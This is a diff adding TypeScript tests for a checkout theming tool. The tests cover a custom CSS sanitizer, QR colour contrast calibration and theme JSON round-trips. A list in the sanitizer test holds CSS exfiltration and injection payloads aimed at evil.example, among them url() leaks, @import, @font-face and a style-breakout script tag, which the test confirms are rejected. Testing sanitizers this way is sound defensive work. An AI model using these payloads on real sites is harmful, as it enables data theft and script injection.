@@ -26,10 +26,12 @@ const DEFAULT_DISPLAY = {
 const DEFAULT_THEME_CONFIG = extractCheckoutThemeConfig(DEFAULT_DISPLAY);
 import {
   buildCheckoutCustomThemeCss,
+  calibrateQrForegroundColor,
   contrastRatio,
   deriveBrandColorPalette,
   normalizeCheckoutHexColor,
 } from "../src/shared/checkout-theme-color.ts";
+import { sanitizeCheckoutCustomCss } from "../src/shared/checkout-custom-css.ts";
 import { renderQrCodeSvg } from "../src/shared/qr-svg.ts";
 import { HTTP_TEST_ADMIN_PASSWORD } from "./http-fixture.ts";
 import { createSitePaymentFixture } from "./site-payment-fixture.ts";
@@ -776,6 +778,110 @@ describe("Checkout Studio preview route, Theme Library & Asset HTTP endpoints", 
       assert.equal(demoErr.error.code, "demo_read_only");
     } finally {
       f.close();
+    }
+  });
+});
+
+describe("safe scoped custom CSS, calibrated QR foreground colors & Studio v2 tokens", () => {
+  it("sanitizes, scopes, and strictly rejects unsafe CSS exfiltration vectors", () => {
+    const valid = sanitizeCheckoutCustomCss(`
+      .checkout-card { border-width: 2px; box-shadow: 0 18px 40px -16px rgba(0,0,0,0.2); }
+      .dark .checkout-card { --checkout-radius-card: 1.5rem; }
+      @media (min-width: 768px) {
+        [data-payable-amount] { letter-spacing: -0.04em; }
+      }
+    `);
+    assert.equal(valid.ok, true);
+    if (valid.ok) {
+      assert.match(valid.css, /\[data-checkout-page\] \.checkout-card/);
+      assert.match(valid.css, /\.dark \[data-checkout-page\] \.checkout-card/);
+      assert.match(valid.css, /@media \(min-width: 768px\)/);
+    }
+
+    const forbiddenSamples = [
+      `@import url("https://evil.example/a.css");`,
+      `.checkout-card { background-image: url(https://evil.example/leak?x=1); }`,
+      `.checkout-card { background-image: image-set("https://evil.example/a.png" 1x); }`,
+      `@font-face { font-family: evil; src: url(https://evil.example/f.woff2); }`,
+      `.checkout-card { color: \\75rl(https://evil.example); }`,
+      `.checkout-card { width: expression(alert(1)); }`,
+      `.checkout-card { background: data:image/png;base64,AAAA; }`,
+      `.checkout-card { position: fixed; z-index: 99999; }`,
+      `.checkout-card { /* unclosed comment`,
+      `</style><script>alert(1)</script>`,
+    ];
+    for (const sample of forbiddenSamples) {
+      const res = sanitizeCheckoutCustomCss(sample);
+      assert.equal(res.ok, false, `Expected CSS to be rejected: ${sample}`);
+    }
+
+    const combined = buildCheckoutCustomThemeCss({
+      brandColor: "#1677ff",
+      brandSecondaryColor: "#0284c7",
+      customCss: `.checkout-card { border-width: 2px; }`,
+    });
+    assert.match(combined, /--checkout-gradient-end:/);
+    assert.match(combined, /\[data-checkout-page\] \.checkout-card \{ border-width: 2px; \}/);
+  });
+
+  it("calibrates custom QR foreground colors to >= 8:1 contrast and stays 100% jsQR-scannable", () => {
+    const payload = "https://qr.alipay.com/fkx19283746501928374650";
+    for (const rawColor of ["#003a8c", "#10b981", "#facc15", "#ff7eb6", "#0f172a"]) {
+      const calibrated = calibrateQrForegroundColor(rawColor);
+      assert.ok(
+        contrastRatio(calibrated, "#ffffff") >= 8.0,
+        `Expected ${rawColor} -> ${calibrated} to reach >= 8:1 contrast vs white`,
+      );
+      const svg = renderQrCodeSvg(payload, {
+        dotStyle: "rounded",
+        centerBadge: "alipay",
+        fgColor: rawColor,
+      });
+      assert.ok(svg.includes(calibrated), `Expected SVG to contain calibrated color ${calibrated}`);
+      const raster = rasterizeQrSvg(svg);
+      const decodeQr = (
+        typeof jsQR === "function" ? jsQR : jsQR.default
+      ) as (
+        rgba: Uint8ClampedArray,
+        w: number,
+        h: number,
+      ) => { readonly data: string } | null;
+      const decoded = decodeQr(raster.data, raster.width, raster.height);
+      assert.equal(decoded?.data, payload, `Failed to decode QR with custom fgColor ${rawColor}`);
+    }
+  });
+
+  it("round-trips new v2 layouts and customization tokens through JSON theme export & import", () => {
+    const exported = exportCheckoutThemeJson(
+      {
+        ...DEFAULT_DISPLAY,
+        checkout_desktop_layout: "showcase",
+        checkout_brand_color: "#2563eb",
+        checkout_brand_secondary_color: "#0284c7",
+        checkout_surface_style: "mesh",
+        checkout_card_width: "wide",
+        checkout_density: "spacious",
+        checkout_amount_emphasis: "hero",
+        checkout_qr_fg_color: "#0f2d66",
+        checkout_qr_size: "lg",
+        checkout_banner_align: "center",
+        checkout_custom_css: `.checkout-card { border-width: 2px; }`,
+      },
+      "沉浸展台 Pro",
+    );
+    const parsed = parseCheckoutThemeJson(exported);
+    assert.equal(parsed.ok, true);
+    if (parsed.ok) {
+      assert.equal(parsed.config.checkout_desktop_layout, "showcase");
+      assert.equal(parsed.config.checkout_brand_secondary_color, "#0284c7");
+      assert.equal(parsed.config.checkout_surface_style, "mesh");
+      assert.equal(parsed.config.checkout_card_width, "wide");
+      assert.equal(parsed.config.checkout_density, "spacious");
+      assert.equal(parsed.config.checkout_amount_emphasis, "hero");
+      assert.equal(parsed.config.checkout_qr_fg_color, "#0f2d66");
+      assert.equal(parsed.config.checkout_qr_size, "lg");
+      assert.equal(parsed.config.checkout_banner_align, "center");
+      assert.equal(parsed.config.checkout_custom_css, `.checkout-card { border-width: 2px; }`);
     }
   });
 });
